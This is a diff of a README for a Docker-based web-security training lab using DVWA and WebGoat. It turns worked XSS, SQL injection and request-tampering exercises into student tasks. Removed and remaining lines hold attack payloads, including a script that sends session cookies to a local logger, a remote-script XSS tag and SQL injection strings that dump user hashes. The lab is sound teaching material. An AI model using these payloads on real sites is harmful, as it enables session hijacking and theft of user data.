@@ -4,32 +4,10 @@
 
 Cybersecurity lab for learning:
   - Cross-Site Scripting (XSS), 
-  - SQL Injection**,
+  - SQL Injection,
   - HTTP request interception, and session hijacking. 
 
 This project uses Docker to run industry-standard practice targets: **DVWA** and **WebGoat**.
-
----
-
-## Quick Start
-
-```bash
-# 1. Start the lab containers
-docker compose up -d
-
-# 2. Wait 1–2 minutes for services to initialize
-docker compose logs -f
-
-# 3. Open your browser and go to DVWA setup
-open http://localhost:4280/setup.php
-# Create/Reset Database → Login: admin / password
-
-# 4. In a new terminal, start the cookie logger
-node cookie_logger.js
-
-# 5. Configure your browser to use Burp proxy (127.0.0.1:8080)
-# Then head to Exercise 1 in the README below
-```
 
 ---
 
@@ -56,6 +34,26 @@ By completing this lab you will be able to:
 | **Firefox** (recommended) | Chrome blocks some XSS payloads with its built-in XSS auditor |
 
 **No prior security experience required.** If you don't know what HTTP cookies are, you'll learn in Exercise 1.
+
+### Installing Docker and Node.js (first-time setup)
+
+If you have never installed Docker or Node.js, install them **before** starting the lab. Check that they work by running `docker --version` and `node --version` (Node.js v22 or higher required).
+
+- **Docker:** [Install Docker](https://docs.docker.com/get-docker/) — official install guide for all platforms. [Docker troubleshooting](https://docs.docker.com/desktop/troubleshoot/overview/).
+- **Node.js:** [Install Node.js](https://nodejs.org/en/download/) — official downloads and install instructions. [Troubleshooting Node.js](https://nodejs.org/en/docs/guides/troubleshooting/).
+
+When both commands succeed, continue with [Step 1: Start the Lab Containers](#step-1-start-the-lab-containers).
+
+---
+
+## Running in a Virtual Machine (VM)
+
+If you use a VM for this lab (e.g. course environment, isolated testing):
+
+- **Run everything inside one VM** — Docker, Node.js, browser, and Burp Suite (or ZAP) all on the same VM. Then all URLs (`localhost:4280`, `localhost:8000`, `127.0.0.1:8080`) work without changes.
+- **VM resources:** Allocate at least **4 GB RAM**, **2 CPU cores**, and **20 GB disk** so Docker (DVWA + WebGoat + MariaDB) and the proxy run smoothly.
+- **Snapshots:** Take a VM snapshot after installing Docker and Node.js (before `docker compose up`). You can reset to that state if something breaks or for a clean rerun.
+- **If you split host and VM:** For example, Docker on the host and browser in the VM (or the opposite), replace `localhost` in the README with the IP of the machine where each service runs (e.g. the host’s IP from the VM, or the VM’s IP from the host). You may need to allow the proxy and cookie logger ports (8080, 8000) through the VM network/firewall.
 
 ---
 
@@ -129,7 +127,7 @@ A proxy tool lets you see and modify every HTTP request. This is **essential** f
 2. Launch Burp → **Proxy** tab → confirm it listens on `127.0.0.1:8080`
 3. Configure your browser to use this proxy (see table below)
 4. Visit http://burp → download the CA certificate
-5. Import it into Firefox:
+5. Import the certificate in your browser:
    - **Firefox:** Settings → Privacy & Security → Certificates → View Certificates → Import → select file → check "Trust this CA"
    - **Chrome:** Settings → Security → Manage Certificates → Import → select file
 
@@ -146,6 +144,8 @@ Download: https://www.zaproxy.org/download/ → default proxy is `127.0.0.1:8080
 | **Firefox** | Settings → Network Settings → Manual proxy configuration → HTTP Proxy: `127.0.0.1`, Port: `8080` |
 | **Chrome** | Settings → System → Proxy settings (opens OS proxy panel) |
 | **Any browser** | Install **FoxyProxy** extension for easy on/off switching |
+
+**Firefox and localhost:** Firefox never proxies `localhost` or `127.0.0.1` — this is built-in and cannot be changed. For Exercise 4, use your machine's IP instead of localhost (e.g. `http://192.168.1.100:4280`). Find your IP: `ipconfig getifaddr en0` (macOS) or `hostname -I` (Linux).
 
 ---
 
@@ -187,32 +187,22 @@ Stolen data is printed to the terminal **and** saved to `stolen_auth_data.txt`.
 2. Click **XSS (Reflected)** in the left sidebar
 3. Type your name (e.g., "Alice") and submit
    - Notice your input appears in the URL: `http://localhost:4280/vulnerabilities/xss_r/?name=Alice`
-4. Test if the page is vulnerable by pasting this URL:
+4. Test if the page is vulnerable by pasting this into the "What's your name?" field:
    ```
-   http://localhost:4280/vulnerabilities/xss_r/?name=<script>alert('XSS')</script>
+   <script>alert('XSS')</script>
    ```
    You should see an alert box pop up ✓
 
-5. Now steal the session cookie using this payload:
-   ```
-   http://localhost:4280/vulnerabilities/xss_r/?name=<script>new Image().src='http://localhost:8000/?cookie='+encodeURIComponent(document.cookie)</script>
-   ```
-   
-6. **Check the cookie logger terminal** — you should see the session cookie printed:
-   ```
-   [2026-02-26T14:00:00.000Z] COOKIE received:
-     PHPSESSID=abc123def456...
-   ```
+5. **Your task:** Stay on this page and use the same "What's your name?" input as in step 4. Craft a payload that sends the session cookie to your cookie logger (http://localhost:8000).
 
-**What happened?**
-- The injected `<script>` tag runs in the victim's browser
-- `document.cookie` returns the session cookie
-- The payload sends it to your logger by loading a fake "image" (browsers load images silently)
-- The server never knew the difference
+6. **How to verify:** Check the terminal where `node cookie_logger.js` is running. If your script worked, you will see the received cookie (and it will be appended to `stolen_auth_data.txt`).
 
-**Learn more:**
-- Try setting DVWA Security Level to **Medium**. Does the payload still work? Why?
-- Click **View Source** on the exercise page to see what filtering was added
+**What happened?** (to complete the exercise)
+- In 1–2 sentences, describe what your payload did: what ran in the browser, and how the cookie reached your logger.
+
+**Learn more** (additional tasks)
+- Set DVWA Security Level to **Medium** and try your payload again. Does it still work? Why or why not?
+- Click **View Source** on the exercise page. What filtering was added compared to Low level?
 
 ---
 
@@ -222,31 +212,33 @@ Stolen data is printed to the terminal **and** saved to `stolen_auth_data.txt`.
 
 **What's the difference from reflected XSS?**
 - Reflected XSS: only fires when victim clicks your crafted link
-- **Stored XSS:** saved in database, fires for every user who views the page (much more dangerous)
+- **Stored XSS:** saved in the database, fires for every user who views the page (much more dangerous)
 
 **Steps:**
 
 1. In DVWA, click **XSS (Stored)**
 2. You see a guest book with **Name** and **Message** fields
-3. Put the cookie-stealing payload in the **Message** field (50-character limit). Use this short payload:
+3. **Your task:** Open `cookie_logger.js` and find the line:
+   ```
+   const STEAL_SCRIPT = `....YOUR_SCRIPT_HERE....`;
+   ```
+   Replace `....YOUR_SCRIPT_HERE....` with your JavaScript that reads the session cookie and sends it to the logger (same logic as Exercise 1, but now in the file). Restart the cookie logger. The logger serves your script at `/s`. In the **Message** field (50-character limit), use this short payload:
    ```html
    <script src="http://localhost:8000/s"></script>
    ```
-   The cookie logger serves a script at `/s` that steals the cookie. If you have more space, you can use the inline version:
-   ```html
-   <script>new Image().src='http://localhost:8000/?cookie='+encodeURIComponent(document.cookie)</script>
-   ```
+   The cookie logger serves your script at `/s` that should steals the cookie.
+
 4. Enter any name (e.g., `test`) and submit
 5. **Reload the page** — the script fires again automatically
-6. Check your cookie logger — it receives the cookie every reload
+6. **How to verify:** Check your cookie logger — it should receives the cookie on every reload
 
-**Why this is dangerous:**
-Imagine this is a public comments section. Every user who visits sends their session cookie to the attacker. The attacker can then hijack their account without knowing their password.
+**What happened?** (to complete the exercise)
+- In 1–2 sentences, describe the difference from reflected XSS: when does the script run, and for whom?
 
-**Learn more:**
-- Open Developer Tools (F12) → **Network** tab → reload the page
-- Can you spot the request to `localhost:8000`? 
+**Learn more** (additional tasks)
+- Open Developer Tools (F12) → **Network** tab → reload the page. Can you spot the request to `localhost:8000`?
 - What information does the browser leak about the victim?
+- Why is stored XSS more dangerous than reflected XSS in a public comments section?
 
 ---
 
@@ -267,24 +259,18 @@ An attacker enters: `1' OR '1'='1` → becomes `SELECT * FROM users WHERE user_i
 
 1. In DVWA, click **SQL Injection**
 2. Enter `1` and submit — you see one user record ✓
-3. Now inject SQL to return all records. Enter:
-   ```
-   1' OR '1'='1
-   ```
-   All users appear ✓
+3. **Your task:** Craft an input that makes the query return **all** user records instead of one.
 
-4. Extract usernames and hashes. Enter:
-   ```
-   1' UNION SELECT user, password FROM users-- -
-   ```
-   You see all users with their MD5-hashed passwords ✓
+4. **Your task:** Craft an input that extracts usernames and password hashes from the database.
 
-**What you learned:**
-Never trust user input in SQL queries. **Parameterized queries** (prepared statements) prevent this completely.
+**How to verify:** If step 3 works, all users appear. If step 4 works, you see usernames with their MD5-hashed passwords.
 
-**Learn more:**
-- Copy one MD5 hash and search on [CrackStation](https://crackstation.net/)
-- Can you recover the plaintext password? Why is plain hashing (without salt) not enough?
+**What happened?** (to complete the exercise)
+- In 1–2 sentences, describe how your injection worked and why it was possible. How would a developer prevent this?
+
+**Learn more** (additional tasks)
+- Copy one MD5 hash and search on [CrackStation](https://crackstation.net/). Can you recover the plaintext password?
+- Why is plain hashing (without salt) not enough?
 
 ---
 
@@ -298,24 +284,21 @@ Never trust user input in SQL queries. **Parameterized queries** (prepared state
 
 1. Confirm Burp is running and your browser is proxied to `127.0.0.1:8080`
 2. In Burp, go to **Proxy → Intercept** → click **Intercept is on**
-3. In your browser, visit http://localhost:4280 and submit the login form with wrong credentials:
+3. In your browser, visit DVWA and submit the login form with wrong credentials. **Firefox users:** Use your machine's IP instead of localhost (e.g. `http://192.168.1.100:4280`) — Firefox never proxies localhost.
    ```
    Username: admin
    Password: wrongpassword
    ```
-4. Burp intercepts the request. You see:
-   ```
-   POST /login.php HTTP/1.1
-   ...
-   username=admin&password=wrongpassword
-   ```
-5. Change `wrongpassword` to `password` in Burp's request editor
-6. Click **Forward** — the modified request reaches the server and you log in ✓
+4. Burp intercepts the login request. You see the POST with `username=admin&password=wrongpassword`.
 
-**What you learned:**
-The browser is **not** a security boundary. Anything sent by the browser can be intercepted and modified. **Server-side validation is mandatory.**
+5. **Your task:** Modify the intercepted request so the login succeeds, then send it to the server.
 
-**Learn more:**
+6. **How to verify:** You should be logged in to DVWA.
+
+**What happened?** (to complete the exercise)
+- In 1–2 sentences, describe what you changed and why it worked. Why is the browser not a security boundary?
+
+**Learn more** (additional tasks)
 - Browse DVWA with Intercept off
 - Check Burp's **Proxy → HTTP history** tab
 - How many requests did your browser make?
@@ -369,7 +352,7 @@ docker compose down -v
 
 ## Deliverables
 
-If this lab is part of an assignment, prepare a report (PDF or Markdown) with:
+Prepare a report with:
 
 1. **Screenshots** — each successful attack (alert box, dumped data, cookie logger output, Burp intercept)
 2. **Captured cookies** — relevant lines from `stolen_auth_data.txt`
@@ -400,6 +383,9 @@ If this lab is part of an assignment, prepare a report (PDF or Markdown) with:
 
 ## Troubleshooting
 
+**Using a VM?**
+- Run Docker, Node, browser, and Burp in the same VM so `localhost` works. See [Running in a Virtual Machine (VM)](#running-in-a-virtual-machine-vm).
+
 **DVWA shows setup page or "database not found"**
 - Expected on first launch
 - Click **Create / Reset Database** at the bottom
@@ -419,6 +405,15 @@ If this lab is part of an assignment, prepare a report (PDF or Markdown) with:
 - Burp: **Proxy → Intercept → Intercept is on**
 - For HTTPS: install proxy CA certificate in browser
 
+**Burp shows only GET requests, or no POST for login**
+- **Firefox never proxies localhost** — it is built-in and cannot be disabled. Use your machine's IP instead: `http://<your-ip>:4280` (e.g. `http://192.168.1.100:4280`). Find your IP: `ipconfig getifaddr en0` (macOS) or `hostname -I` (Linux).
+- Firefox sends requests to `detectportal.firefox.com` when the proxy is on. Click **Forward** on those until the POST appears.
+- Ensure you submit the login form *after* turning Intercept on.
+
+**Page loads forever when using IP**
+- Turn **Intercept off** first, load the page, then turn Intercept on and submit the login form. (Intercept holds requests — if it's on when the page loads, the browser waits indefinitely.)
+- Or use **Proxy → HTTP history**: load the page and submit the form with Intercept off, then find the POST in HTTP history, right-click → Send to Repeater, modify the password, and send.
+
 **XSS alert box doesn't appear**
 - DVWA Security Level set to **Low**?
 - Use **Firefox** (Chrome has built-in XSS auditor that blocks reflected payloads)
@@ -426,12 +421,12 @@ If this lab is part of an assignment, prepare a report (PDF or Markdown) with:
 
 ## Further Learning
 
-- [OWASP Top Ten](https://owasp.org/www-project-top-ten/) — 10 most critical web security risks
+- [OWASP Top Ten](https://owasp.org/Top10/) — 10 most critical web security risks (2025 release)
 - [PortSwigger Web Security Academy](https://portswigger.net/web-security) — free hands-on labs (no install required)
 - [DVWA Documentation](https://github.com/digininja/DVWA)
 - [WebGoat Documentation](https://github.com/WebGoat/WebGoat)
 - [Burp Suite Getting Started](https://portswigger.net/burp/documentation/desktop/getting-started)
-- [OWASP: A03:2021 Injection](https://owasp.org/Top10/A03_2021-Injection/)
+- [OWASP: A05:2025 Injection](https://owasp.org/Top10/2025/A05_2025-Injection/)
 - [CWE-79: Improper Neutralization of Input During Web Page Generation (XSS)](https://cwe.mitre.org/data/definitions/79.html)
 
 ---
